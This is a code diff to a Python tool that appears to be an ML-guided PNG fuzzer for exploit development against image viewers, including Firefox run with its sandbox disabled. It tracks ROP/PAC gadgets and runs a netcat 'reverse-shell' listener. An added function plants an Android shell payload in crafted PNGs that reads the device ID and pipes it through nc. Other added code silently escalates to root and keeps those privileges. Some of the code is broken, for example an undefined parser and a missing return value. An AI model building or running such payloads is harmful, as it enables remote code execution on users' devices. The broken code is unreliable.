@@ -21,6 +21,7 @@ import multiprocessing  # For per-connection reverse-shell workers
 from multiprocessing import Value, Process
 import sys
 from typing import Optional, List, Dict, Union, Callable, Tuple
+import crash_monitor
 import torch # For ML model
 from torch.utils.tensorboard import SummaryWriter # For TensorBoard logging
 from PIL import Image # For TensorBoard image logging
@@ -31,7 +32,7 @@ from typing import Iterator
 import itertools
 import psutil  # For process features
 from crash_monitor import GdbHelper, ApportCrashInfo, monitor_apport_log, parse_apport_report, request_sudo_if_needed
-from data_processor import FuzzingSample, InstrumentationSuggestion, load_and_process_data, _extract_file_features, _extract_elf_features, ELF_FEATURE_VECTOR_SIZE , _extract_apport_crash_features
+from data_processor import FuzzingSample, InstrumentationSuggestion, load_and_process_data, _extract_file_features, _extract_elf_features, ELF_FEATURE_VECTOR_SIZE , _extract_apport_crash_features, resolve_viewer_path, resolve_python_executable
 from ml_fuzzer_model import (
     VAEGAN,
     train_vaegan,
@@ -45,6 +46,11 @@ from ml_fuzzer_model import (
     predict_addresses,
     find_pretrained_model_paths,
     normalize_feature_vector,
+    load_torch_model_with_metadata,
+    save_torch_model_with_metadata,
+    ADDRESS_FUZZ_TYPES,
+    ADDRESS_CHAIN_TYPES,
+    resolve_training_device,
 )  # New import for LIME and AddressOracle
 import pil_loader # New import for pil_loader.py
 from lime_explainer import LimeExplainer, plot_and_log_lime_explanation # New imports for LIME
@@ -495,11 +501,15 @@ class AsyncServerProcess:
         self.pid = os.getpid()  # Use current process PID
         self.shutdown_event = threading.Event()  # Signal for graceful shutdown
         self.server_holder = {}  # Dict to hold reference to server instance for status queries
+        self.has_connections_ = False  # Track if server has received any connections
+
     
     def start(self):
         """Start the server in background thread."""
         self.shutdown_event.clear()  # Reset shutdown signal
         self.server_holder.clear()  # Clear old reference
+        self.has_connections_ = False  # Reset connection tracking
+
         self.thread = threading.Thread(
             target=_run_async_server,
             args=(self.port, self.log_file, self.shutdown_event, self.server_holder),
@@ -522,6 +532,12 @@ class AsyncServerProcess:
             self.returncode = 1
             logger.warning(f"Async server thread on port {self.port} has died unexpectedly")
             return self.returncode
+        if self.shutdown_event.is_set():
+            self.returncode = 0
+            logger.info(f"Async server on port {self.port} has been signaled to shutdown")
+            return self.returncode
+        
+       
         return None  # Still running
     
     def wait(self, timeout: Optional[float] = None) -> int:
@@ -542,6 +558,27 @@ class AsyncServerProcess:
         self.shutdown_event.set()  # Signal server to shutdown
         self.returncode = -9
 
+    def stop(self):
+        """Stop the server gracefully."""
+        logger.debug(f"Stopping async server on port {self.port}")
+        self.shutdown_event.set()  # Signal server to shutdown
+        if self.thread:
+            self.thread.join(timeout=5)
+        self.returncode = 0 
+
+    def on_read_complete(self):
+        """Callback when a read operation completes (for future extension)."""
+        logger.debug(f"Async server on port {self.port} completed a read operation")
+    def on_write_complete(self):
+        """Callback when a write operation completes (for future extension)."""
+        logger.debug(f"Async server on port {self.port} completed a write operation")
+
+    def __del__(self):
+        """Ensure server is stopped when object is deleted."""
+        self.thread.stop() if self.thread and self.thread.is_alive() else None
+        self.stop() 
+    
+    
 
 def validate_operational_netcat_session(file: Optional[str] = None, timeout: int = 5) -> bool:
     """Validate that the netcat listening session is operational.
@@ -1539,13 +1576,19 @@ def start_netcat_listener(port: int = 24444, log_dir: str = os.path.join("logs",
                 # Create and start async server wrapper
                 async_proc = AsyncServerProcess(port=port, log_file=nc_output_file)
                 async_proc.start()
-                
+                #ensure the process is running
+
+                print(f"Async payload server started on port {port}, logging to {nc_output_file}")
                 # Verify server is running
                 time.sleep(0.2)
                 if async_proc.poll() is not None:
                     raise RuntimeError("Async server failed to start")
+
                 
                 logger.info(f"✓ Async payload server started successfully on port {port}; logging to {nc_output_file}")
+                
+                
+                
                 return async_proc, nc_output_file, None
             
             except Exception as e:
@@ -1711,7 +1754,8 @@ def respawn_fuzzer_process(argv: List[str], old_process=None):
     gracefully_shutdown_process(old_process)
     worker_argv = [arg for arg in argv if arg != "--_fuzzer-worker"]
     worker_argv.append("--_fuzzer-worker")
-    venv_python = os.path.expanduser("~/nvenv/bin/python")
+    worker_argv.append("--silent")
+    venv_python = resolve_python_executable()
     python_executable = venv_python if os.path.exists(venv_python) else sys.executable
     env = os.environ.copy()
     if old_process is not None:
@@ -3321,8 +3365,8 @@ class UnifiedFuzzer:
         self.use_intelligent = use_intelligent
         self.use_legacy = use_legacy
         # Define the path to the virtual environment python executable
-        venv_python = os.path.expanduser("~/nvenv/bin/python")
-        self.device = torch.device("cuda" if torch.cuda.is_available() else "mps" if torch.backends.mps.is_available() else  "cpu")
+        venv_python = resolve_python_executable()
+        self.device = resolve_training_device()
         self.gadget_names = ["pop_x0_x1_ret", "ldr_x0_x1_br_x0", "vop_ldr_str_q0", "pacia_x30", "autia_x30", "ldraa_x0_x1", "blraa_x0", "vop_ldr_d0_x1", "vop_str_d0_x0"]
         self.address_samples = []
         self.use_oracle = True
@@ -3330,10 +3374,17 @@ class UnifiedFuzzer:
         self.viewers = [
             {"name": "png_consumer", "cmd": ["./png_consumer"]},
             {"name": "eog", "cmd": ["/usr/bin/eog"]},
-            {"name": "firefox", "cmd": ["/snap/bin/firefox", "--headless", "-chrootClient", "0", "-sandboxreporter", "--disable-sandbox", "--no-remote"]},
+            {"name": "firefox", "cmd": [resolve_viewer_path("firefox"), "--headless", "-chrootClient", "0", "-sandboxreporter", "--disable-sandbox", "--no-remote"]},
             {"name": "PIL", "cmd": [venv_python, "pil_loader.py"]} # Ensure absolute path for venv python
         ]
-        address_feature_dim = 25 + ELF_FEATURE_VECTOR_SIZE + len(self.viewers) + 3
+        address_feature_dim = (
+            31
+            + ELF_FEATURE_VECTOR_SIZE
+            + len(self.viewers)
+            + 3
+            + len(ADDRESS_FUZZ_TYPES)
+            + len(ADDRESS_CHAIN_TYPES)
+        )
         self.oracle = AddressOracle(address_feature_dim, len(self.gadget_names))
         # Try to load saved Oracle from common model locations
         oracle_candidates = find_pretrained_model_paths(model_names=["address_oracle.pth", "address_oracle_old.pth"])
@@ -3342,7 +3393,17 @@ class UnifiedFuzzer:
         for oracle_path in oracle_candidates:
             try:
                 if os.path.exists(oracle_path):
-                    self.oracle.load_state_dict(torch.load(oracle_path, map_location=self.device))
+                    load_torch_model_with_metadata(
+                        oracle_path,
+                        self.oracle,
+                        map_location=self.device,
+                        strict=True,
+                        expected_meta_parameters={
+                            "model_type": "AddressOracle",
+                            "input_dim": address_feature_dim,
+                            "output_dim": len(self.gadget_names),
+                        },
+                    )
                     self.use_oracle = True
                     self.oracle_accuracy = 1.0
                     logger.info(f"Loaded AddressOracle model from {oracle_path}")
@@ -3705,7 +3766,7 @@ class UnifiedFuzzer:
             # Calculate output_dim based on fuzz_types and chain_types
             calculated_output_dim = len(self.fuzz_types_for_ml) + len(self.chain_types_for_ml) + 2
             self.ml_model = VAEGAN(input_dim=calculated_input_dim, latent_dim=20, output_dim=calculated_output_dim)
-            self.device = "cuda" if torch.cuda.is_available() else "cpu"
+            self.device = str(resolve_training_device())
             self.ml_model.to(self.device)
             
             vae_candidates = find_pretrained_model_paths(model_names=["vaegan_fuzzer_model.pth", "vaegan_model.pth", "vaegan.pth"])
@@ -3716,7 +3777,17 @@ class UnifiedFuzzer:
                 if not os.path.exists(model_path):
                     continue
                 try:
-                    self.ml_model.load_state_dict(torch.load(model_path, map_location=self.device), strict=False)
+                    load_torch_model_with_metadata(
+                        model_path,
+                        self.ml_model,
+                        map_location=self.device,
+                        strict=False,
+                        expected_meta_parameters={
+                            "model_type": "VAEGAN",
+                            "input_dim": calculated_input_dim,
+                            "output_dim": calculated_output_dim,
+                        },
+                    )
                     logger.info(f"Loaded pre-trained VAEGAN model from {model_path} (strict=False to allow size mismatches).")
                     loaded_model = True
                     break
@@ -3752,7 +3823,17 @@ class UnifiedFuzzer:
             model_path = "models/vaegan_fuzzer_model.pth"
             if os.path.exists(model_path):
                 try:
-                    self.ml_model.load_state_dict(torch.load(model_path, map_location=self.device), strict=False)
+                    load_torch_model_with_metadata(
+                        model_path,
+                        self.ml_model,
+                        map_location=self.device,
+                        strict=False,
+                        expected_meta_parameters={
+                            "model_type": "VAEGAN",
+                            "input_dim": dataset.input_dim,
+                            "output_dim": dataset.output_dim,
+                        },
+                    )
                     logger.info(f"Re-loaded pre-trained VAEGAN model with updated dimensions from {model_path} (strict=False).")
                 except Exception as e:
                     logger.error(f"Failed to re-load VAEGAN model after dimension update: {e}. Proceeding with fresh training.")
@@ -3760,12 +3841,25 @@ class UnifiedFuzzer:
         if self.ml_model:
             logger.info("Starting VAE/GAN model training...")
             writer = SummaryWriter("runs/fuzzing")
-            train_vaegan(self.ml_model, dataset, epochs=epochs, writer=writer, batch_size=32, device=self.device) # Use passed epochs
+            train_vaegan(self.ml_model, dataset, epochs=epochs, writer=writer, batch_size=128, device=self.device) # Use passed epochs
             writer.close()
             
             # Save the trained model
             model_path = "models/vaegan_fuzzer_model.pth"
-            torch.save(self.ml_model.state_dict(), model_path)
+            save_torch_model_with_metadata(
+                model_path,
+                self.ml_model,
+                {
+                    "model_type": "VAEGAN",
+                    "input_dim": dataset.input_dim,
+                    "latent_dim": 20,
+                    "output_dim": dataset.output_dim,
+                    "fuzz_types": self.fuzz_types_for_ml,
+                    "chain_types": self.chain_types_for_ml,
+                    "max_payload_offset": self.max_payload_offset,
+                    "max_trigger_offset": self.max_trigger_offset,
+                },
+            )
             logger.info(f"Trained VAEGAN model saved to {model_path}")
 
             if generate_lime_explanations:
@@ -3885,13 +3979,13 @@ class UnifiedFuzzer:
         gdb_crash_features = [0.0] * 5
         leaked_addresses_features = [0.0] * 3
         apport_crash_features = [0.0] * 5
-        venv_python = os.path.expanduser("~/nvenv/bin/python")
+        venv_python = resolve_python_executable()
         # Determine ELF path for the viewer (same logic as in data_processor.py)
         viewer_elf_paths = {
             "png_consumer": "./png_consumer", # Local executable
             # Add other specific mappings if needed
-            "firefox":"/snap/bin/firefox",
-            "PIL": f"{venv_python}", # Assuming pil_loader.py is run with venv python
+            "firefox": resolve_viewer_path("firefox"),
+            "PIL": venv_python,
             "eog":"/usr/bin/eog" 
             
             }
@@ -4746,6 +4840,7 @@ class UnifiedFuzzer:
                     # Log to TensorBoard if not png_consumer
                     if viewer_name != "png_consumer" and status == "SUCCESS":
                         try:
+                            create_skia_sample(test_file_path, payload, unique_id, viewer_name, fuzz_type, current_payload_offset, current_trigger_offset) 
                             writer = SummaryWriter(f"runs/fuzzing/validated_payloads")
                             log_validated_payload_to_tensorboard(
                                 writer, test_file_path, viewer_name, fuzz_type, 
@@ -5337,25 +5432,98 @@ class UnifiedFuzzer:
                         logger.debug(f"Error cleaning up suspended process {key}: {e}")
                 _suspended_viewer_processes.clear()
 
-def main():
-    parser = argparse.ArgumentParser()
-    parser.add_argument("--_fuzzer-worker", action="store_true", help=argparse.SUPPRESS)
-    parser.add_argument("--source", type=str, default="generated_image_samples", help="Source directory for PNG files (for folder fuzzing).")
-    parser.add_argument("--platform", type=str, default=platform.platform().lower().replace("-", "_"), help="Platform identifier.")
-    parser.add_argument("--single", type=str, help="Path to a single PNG file to fuzz.")
-    parser.add_argument("--advisor", action="store_true", help="Enable advisor mode (log suggestions, don't apply).")
-    parser.add_argument("--legacy", action="store_true", help="Enable legacy fuzzing (no intelligent suggestions).")
-    parser.add_argument("--intelligent", action="store_true", help="Enable intelligent fuzzing (apply suggestions).")
-    parser.add_argument("--train", action="store_true", help="Train the ML model using historical data.")
-    parser.add_argument("--data_dirs", nargs='+', default=["fuzz_results_single"], help="Directories containing historical fuzzing data for training.")
-    parser.add_argument("--epochs", type=int, default=10, help="Number of training epochs for the ML model.") # New argument
-    parser.add_argument("--explain_lime", action="store_true", help="Generate LIME explanations after training the ML model.") # New argument
-    args = parser.parse_args()
+def recalculate_png_checksum(content: bytes) -> bytes:
+    """Recalculates the PNG CRC checksums for all chunks in the given content."""
+    import struct
+    import zlib
+
+    def update_crc(chunk_type: bytes, chunk_data: bytes) -> bytes:
+        crc = zlib.crc32(chunk_type)
+        crc = zlib.crc32(chunk_data, crc)
+        return struct.pack(">I", crc & 0xffffffff)
+
+    offset = 8  # Skip PNG signature
+    while offset < len(content):
+        if offset + 8 > len(content):
+            break  # Not enough data for length and type
+        length = struct.unpack(">I", content[offset:offset + 4])[0]
+        chunk_type = content[offset + 4:offset + 8]
+        chunk_data_start = offset + 8
+        chunk_data_end = chunk_data_start + length
+        if chunk_data_end + 4 > len(content):
+            break  # Not enough data for chunk data and CRC
+        chunk_data = content[chunk_data_start:chunk_data_end]
+        new_crc = update_crc(chunk_type, chunk_data)
+        content = content[:chunk_data_end] + new_crc + content[chunk_data_end + 4:]
+        offset = chunk_data_end + 4
+
+    return content
+
+def create_skia_sample(test_file_path, payload, unique_id, viewer_name, fuzz_type, current_payload_offset, current_trigger_offset) -> bool:
+    """Creates a Skia sample with the given payload and parameters."""
+    try:
+        # Ensure the test file exists
+        if not os.path.exists(test_file_path):
+            logger.error(f"Base PNG file not found for Skia sample creation: {test_file_path}")
+            return False
+
+        #payload was already injected, replace the payload with the new one for Skia (android ) with /system/bin/sh reverse shell payload using nc because we can't write to /device/tcp/24444 directly from the Skia viewer, so we need to use a reverse shell to confirm execution. 
+
+        #first copy the file to ensure we are not modifying the original file, and to ensure we have a clean slate for the Skia sample creation. 
+
+        new_test_file_path = test_file_path.replace(".png", f"_skia_{unique_id}.png") 
+        shutil.copy(test_file_path, new_test_file_path) 
+
+
+        
+
+        injection_success = False
+
+        android_payload = f"settings get secure android_id| system/bin/echo \'{unique_id} successfully gained RCE \' '| /system/bin/nc localhost 24444"
+        #pad the payload to ensure it fits within the allocated space for replacing the previous payload, and to avoid buffer overflow issues. The padding length should be calculated based on the original payload size and the new payload size.
+        padding_length = max(0, len(payload) - len(android_payload)) 
+
+        padded_android_payload = android_payload + (' ' * padding_length)
+
+        #replace the payload in the test file with the new padded android payload using regex or binary patching, ensuring that the payload is correctly aligned and does not corrupt the PNG structure. This may involve locating the original payload offset and replacing it with the new payload while preserving the integrity of the PNG file format. 
+
+        try:
+            with open(new_test_file_path, 'rb') as f:
+                content = f.read()
+
+            # Replace the original payload with the new padded android payload
+            original_payload_bytes = payload.encode('utf-8')
+            new_payload_bytes = padded_android_payload.encode('utf-8')
+
+            if original_payload_bytes in content:
+                content = content.replace(original_payload_bytes, new_payload_bytes)
+                # Recalculate CRC checksums for all chunks after modification
+                content = recalculate_png_checksum(content)
+
+                with open(new_test_file_path, 'wb') as f:
+                    f.write(content)
+
+                injection_success = True
+                logger.info(f"Successfully created Skia sample with injected payload at {new_test_file_path}")
+            else:
+                logger.error("Original payload not found in the PNG file; cannot replace for Skia sample.")
+                injection_success = False
+        except Exception as e:
+            logger.error(f"Error during payload injection for Skia sample: {e}")
+            injection_success = False
+    except Exception as e:
+        logger.error(f"Exception during Skia sample creation: {e}")
+        return False
+    
+def main(args):
+
+
+   
 
     #if fuzzer_worker - set respawn to true and set the _re_sudo flag to true, so that the worker can request sudo without user prompt, since the fuzzer may need to raise RLIMIT_NOFILE and setuid/setgid to root for certain operations. This is especially important for intelligent/advisor modes that may require elevated privileges for certain fuzzing operations. 
-    if args._fuzzer_worker:
-        global _re_sudo
-        _re_sudo ='y'
+    if args._fuzzer_worker or args.silent:
+        global re_sudo
+        re_sudo ='y'
 
     # Ensure only one of --legacy or --intelligent is active
     if args.legacy and args.intelligent:
@@ -5364,7 +5532,7 @@ def main():
         parser.error("Cannot use --advisor and --intelligent simultaneously. Advisor logs suggestions, Intelligent applies them.")
 
     if not args._fuzzer_worker:
-        worker_args = [arg for arg in sys.argv[1:] if arg != "--_fuzzer-worker"]
+        worker_args = [arg for arg in sys.argv[1:] if arg != "--_fuzzer-worker"] 
         worker = respawn_fuzzer_process(worker_args)
         logger.info("Fuzzer supervisor started worker PID %s", worker.pid)
         try:
@@ -5523,47 +5691,79 @@ def monitor_tmp_dir(trigger_string: str, timeout: int = 5) -> Optional[str]:
 if __name__ == "__main__":
     #move netcat log files from ./logs/files/netcat to ./logs/files/netcat/old subdirectory
     #move only the log files, not the entire directory, to preserve any existing directory structure or permissions 
-    for filename in os.listdir("./logs/files/netcat"):
-        file_path = os.path.join("./logs/files/netcat", filename)
-        if os.path.isfile(file_path):
-            old_dir = "./logs/files/netcat/old"
-            os.makedirs(old_dir, exist_ok=True)
-            shutil.move(file_path, os.path.join(old_dir, filename))
+    parser = argparse.ArgumentParser()
+    parser.add_argument("--_fuzzer-worker", action="store_true", help=argparse.SUPPRESS)
+    parser.add_argument("--source", type=str, default="generated_image_samples", help="Source directory for PNG files (for folder fuzzing).")
+    parser.add_argument("--platform", type=str, default=platform.platform().lower().replace("-", "_"), help="Platform identifier.")
+    parser.add_argument("--single", type=str, help="Path to a single PNG file to fuzz.")
+    parser.add_argument("--advisor", action="store_true", help="Enable advisor mode (log suggestions, don't apply).")
+    parser.add_argument("--legacy", action="store_true", help="Enable legacy fuzzing (no intelligent suggestions).")
+    parser.add_argument("--intelligent", action="store_true", help="Enable intelligent fuzzing (apply suggestions).")
+    parser.add_argument("--train", action="store_true", help="Train the ML model using historical data.")
+    parser.add_argument("--data_dirs", nargs='+', default=["fuzz_results_single"], help="Directories containing historical fuzzing data for training.")
+    parser.add_argument("--epochs", type=int, default=10, help="Number of training epochs for the ML model.") # New argument
+    parser.add_argument("--explain_lime", action="store_true", help="Generate LIME explanations after training the ML model.") # New argument
+    parser.add_argument("--log-level", type=str, default="INFO", help="Logging level (DEBUG, INFO, WARNING, ERROR).")
+    parser.add_argument("--silent", action="store_true", help="Suppress console input, assume yes on all ask only for sudo password;")
+
+    args = parser.parse_args()
+
             
     #check worker in options to see if the process is respawned, avoid calling user input by turning the global flag on the crash_monitor.py to allow sudo without user prompt, since the fuzzer may need to raise RLIMIT_NOFILE and setuid/setgid to root for certain operations. This is especially important for intelligent/advisor modes that may require elevated privileges for certain fuzzing operations. 
 
-    respawned = os.environ.get("FUZZER_RESPAWNED", "0") == "1" 
+    respawned = True if args._fuzzer_worker or args.silent else False
+
+
     if respawned:
         logger.info("Fuzzer respawned; skipping sudo prompt to avoid blocking in non-interactive mode.")
-        global _re_sudo # = True 
-        _re_sudo = 'y'
+        crash_monitor.re_sudo = 'y'  # = True 
+        #re_sudo = 'y'
+    else:
+        logger.info("Fuzzer started in interactive mode; sudo may be requested if needed.")
+        for filename in os.listdir("./logs/files/netcat"):
+                file_path = os.path.join("./logs/files/netcat", filename)
+                if os.path.isfile(file_path):
+                    old_dir = "./logs/files/netcat/old"
+                    os.makedirs(old_dir, exist_ok=True)
+                    shutil.move(file_path, os.path.join(old_dir, filename))
+
     
-    request_sudo_if_needed()
-    try:
-        import resource
-        soft, hard = resource.getrlimit(resource.RLIMIT_NOFILE)
-        print(f'current limits : soft --> {soft}, hard-->{hard} ')
-        # Try to raise to the hard limit (or to a sensible max if hard < 4096).
-        # try to set uid and gid to 0 (root) if not already, to ensure we can raise limits 
-        
-        previousuid = os.getuid()
-        previousgid = os.getgid()
-        os.setgid(0)
-        os.setuid(0)
+        sudo_ = request_sudo_if_needed()
+        if sudo_:
+            logger.info("Sudo privileges seemed to be acquired successfully.")
+        else:
+            logger.warning("Sudo privileges were not acquired. Some operations may fail if they require elevated permissions.")
 
+        try:
+            import resource
+            soft, hard = resource.getrlimit(resource.RLIMIT_NOFILE)
+            print(f'current limits : soft --> {soft}, hard-->{hard} ')
+            # Try to raise to the hard limit (or to a sensible max if hard < 4096).
+            # try to set uid and gid to 0 (root) if not already, to ensure we can raise limits 
+            
+            try:
+                previousuid = os.getuid()
+                previousgid = os.getgid()
+                effectiveuid = os.geteuid()
+                effectivegid = os.getegid()
+                if effectiveuid != 0 or effectivegid != 0:
+                    logger.debug(f"Current effective UID/GID: {effectiveuid}/{effectivegid}. Attempting to set to root (0/0).") 
 
-        
-        new_soft = hard*2# min(hard, -1  )
-        #fix setrlimit to raise soft limit to hard limit, or to a sensible max if hard < 4096 
-        #DEBUG:__main__:Could not raise RLIMIT_NOFILE: posix.setgid() takes exactly one argument (2 given)
+                os.setgid(0)
+                os.setuid(0)
+            except Exception as exc:
+                logger.debug(f"Could not setuid/setgid to root: {exc}")
+                
+            new_soft = hard if hard < 4096 else 4096
+            
+            resource.setrlimit(resource.RLIMIT_NOFILE, (new_soft, hard*4))
+            logger.debug(f"Set RLIMIT_NOFILE to {new_soft}/{hard}")
 
-        resource.setrlimit(resource.RLIMIT_NOFILE, (new_soft, hard*4))
-        logger.debug(f"Set RLIMIT_NOFILE to {new_soft}/{hard}")
-    except Exception as exc:
-        logger.debug(f"Could not raise RLIMIT_NOFILE: {exc}")
+        except Exception as exc:
+                logger.debug(f"Could not raise RLIMIT_NOFILE: {exc}")
 
-        #set uid/gid
-        os.setuid(previousuid)
-        os.setgid(previousgid)
+            #keep privileges for the duration of the fuzzing session, but drop them back to previous uid/gid after the main function completes
+            #os.setuid(previousuid)
+            #os.setgid(previousgid)
 
-    main()
+    main(args)
